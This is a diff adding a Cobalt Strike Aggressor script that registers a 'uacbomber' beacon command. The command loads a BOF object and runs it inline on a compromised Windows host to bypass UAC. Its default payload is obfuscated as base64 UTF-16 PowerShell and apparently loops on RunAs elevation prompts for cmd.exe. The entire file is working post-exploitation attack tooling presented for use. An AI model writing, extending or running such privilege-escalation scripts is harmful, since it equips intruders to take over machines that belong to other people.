@@ -1,0 +1,49 @@
+# uacbomber.cna - Cobalt Strike Aggressor Script for UAC Bypass BOF
+
+# $1 = beacon ID
+# $2 = base64 encoded PowerShell payload (optional)
+
+alias uacbomber {
+    local('$handle $data $args $payload');
+
+    # Check if payload argument is provided
+    if (size(@_) >= 2) {
+        $payload = $2;
+    } else {
+        # Use default UAC bypass payload if none provided
+        $payload = "dAByAHkAIAB7ACAAdABoAHIAbwB3ACAAIgAiACAAfQAgAGMAYQB0AGMAaAAgAHsAIAB3AGgAaQBsAGUAIAAoACAALQBuAG8AdAAgACQAPwAgACkAewAgAHQAcgB5ACAAewAgAFMAdABhAHIAdAAtAFAAcgBvAGMAZQBzAHMAIABjAG0AZAAuAGUAeABlACAALQBWAGUAcgBiACAAUgB1AG4AQQBzACAAfQAgAGMAYQB0AGMAaAAgAHsAIABXAHIAaQB0AGUALQBFAHIAcgBvAHIAIAAiACIAIAAtAEUAcgByAG8AcgBBAGMAdABpAG8AbgAgAFMAaQBsAGUAbgB0AGwAeQBDAG8AbgB0AGkAbgB1AGUAIAB9ACAAfQAgAH0A";
+        blog($1, "No payload provided, using default UAC bypass payload");
+    }
+
+    # Read the BOF object file
+    $handle = openf(script_resource("uacbomber.o"));
+    if (null($handle)) {
+        berror($1, "uacbomber: could not open uacbomber.o");
+        return;
+    }
+    
+    $data = readb($handle, -1);
+    closef($handle);
+
+    # Pack arguments: base64 payload
+    # "z" = C string
+    $args = bof_pack($1, "z", $payload);
+
+    # Create task
+    btask($1, "Executing UAC bypass with custom payload");
+
+    # Execute the BOF (inline)
+    beacon_inline_execute($1, $data, "go", $args);
+}
+
+# Register the command with Cobalt Strike
+beacon_command_register(
+    "uacbomber", 
+    "Execute UAC bypass with custom base64 PowerShell payload", 
+    "Synopsis: uacbomber [base64-payload]\n\nIf no payload is provided, uses default UAC bypass technique."
+);
+
+# Print load message
+println("[+] uacbomber.cna loaded successfully!");
+println("[+] Command: uacbomber [base64-payload]");
+println("[+] Description: Execute UAC bypass with custom base64 PowerShell payload");
